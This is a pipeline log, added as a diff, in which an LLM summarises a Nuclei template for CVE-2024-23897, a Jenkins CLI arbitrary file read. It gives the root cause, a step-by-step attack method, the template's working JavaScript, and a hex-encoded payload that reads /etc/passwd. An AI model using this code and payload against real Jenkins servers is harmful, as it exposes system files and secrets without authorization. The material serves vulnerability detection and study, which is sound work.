@@ -1,0 +1,51 @@
+2026-08-07 12:42:18,690 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/javascript/cves/2024/CVE-2024-23897.yaml...
+2026-08-07 12:42:32,251 - INFO     - Found CVE ID(s): CVE-2024-23897
+2026-08-07 12:42:32,471 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 12:42:37,211 - INFO     - Distilled thought-template:
+### Vulnerability Class: Arbitrary File Read in Jenkins < 2.441 and LTS <= 2.426.2 (CVE-2024-23897, CWE-200)
+
+**Core Principle / Root Cause**: The vulnerability stems from an insecure feature within the Jenkins CLI command parser. The parser automatically processes arguments starting with an '@' character by replacing the argument with the contents of the file specified by the subsequent path. Because this feature was enabled by default and lacked proper access controls or input sanitization, unauthenticated remote attackers could abuse it to read arbitrary files from the Jenkins controller file system based on the privileges of the Jenkins process.
+
+**Attack Pattern / Methodology**:
+- **Protocol & Endpoint**: The interaction takes place over HTTP via the Jenkins CLI endpoint (`/cli?remoting=false`), utilizing a dual-connection mechanism (`download` and `upload` sides) tied together via a unique session identifier in the `Session` HTTP header.
+- **Payload Structure**: The attack payload utilizes a binary-encoded Jenkins CLI protocol stream where an argument is injected with an '@' character followed by a target file path (e.g., `@/etc/passwd`). 
+- **Expansion Mechanism**: When the CLI command parser processes the incoming stream, it interprets the '@' prefix, reads the requested file from the underlying controller file system, and inserts its contents into the command execution flow, which are subsequently leaked back through the response.
+
+**Detection / Verification Strategy**:
+- **Port and Service Discovery**: Verify that the Jenkins service is accessible and determine whether HTTP or HTTPS (TLS) is required.
+- **Session Initialization**: Send an initial HTTP POST request to `/cli?remoting=false` with the `Side: download` header and a generated session identifier to establish the receive channel.
+- **Malicious Payload Transmission**: Send a second HTTP POST request to the same endpoint with the `Side: upload` header and the body containing the serialized CLI command with the file-expansion payload (e.g., `@/etc/passwd`).
+- **Response Analysis**: Inspect the response for error strings or leaked file contents (such as lines matching standard system files like `root:x:` in `/etc/passwd`) to confirm the arbitrary file read capability.
+
+**Concrete Example Analysis**:
+The provided Nuclei template implements a verification script utilizing JavaScript extensions to interact with the vulnerable Jenkins CLI protocol over TCP/TLS:
+
+```javascript
+javascript:
+  - pre-condition: |
+      isPortOpen(Host,Port);
+    code: |
+      let m = require('nuclei/net');
+      let address = `${Host}:${Port}`;
+      let session_id = 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, c => (c === 'x' ? Math.random() * 16 | 0 : (Math.random() * 16 | 0 & 0x3 | 0x8)).toString(16));
+      let conn, conn2;
+
+      try { conn = m.OpenTLS('tcp', address) } catch { conn = m.Open('tcp', address)}
+      conn.Send(`POST /cli?remoting=false HTTP/1.1\r\nHost:${Host}\r\nSession: ${session_id}\r\nSide: download\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 0\r\n\r\n`);
+      resp = conn.RecvString(1000)
+
+      try { conn2 = m.OpenTLS('tcp', address) } catch { conn2 = m.Open('tcp', address)}
+      conn2.Send(`POST /cli?remoting=false HTTP/1.1\r\nHost:${Host}\r\nContent-type: application/octet-stream\r\nSession: ${session_id}\r\nSide: upload\r\nConnection: keep-alive\r\nContent-Length: 163\r\n\r\n${Body}`)
+      resp2 = conn.RecvString(1000)
+```
+
+- **Why it works**: 
+  1. The script dynamically generates a unique `session_id` to correlate the upload and download channels.
+  2. It opens a connection for the `download` side to prepare the server for returning output.
+  3. It opens a second connection for the `upload` side, transmitting the binary-encoded payload defined in the variables section:
+     ```yaml
+     variables:
+       payload: "{{hex_decode('0000000e00000c636f6e6e6563742d6e6f64650000000e00000c402f6574632f706173737764000000070200055554462d3800000007010005656e5f41450000000003')}}"
+     ```
+     This hex-decoded payload contains a command (`connect-node`) paired with the argument `@/etc/passwd`. 
+  4. The Jenkins CLI parser encounters the `@` symbol, expands it into the contents of `/etc/passwd`, and leaks the file data back to the attacker, which is matched by the regular expression extractor (`'\b([a-z_][a-z0-9_-]{0,31})\:x\:'`).
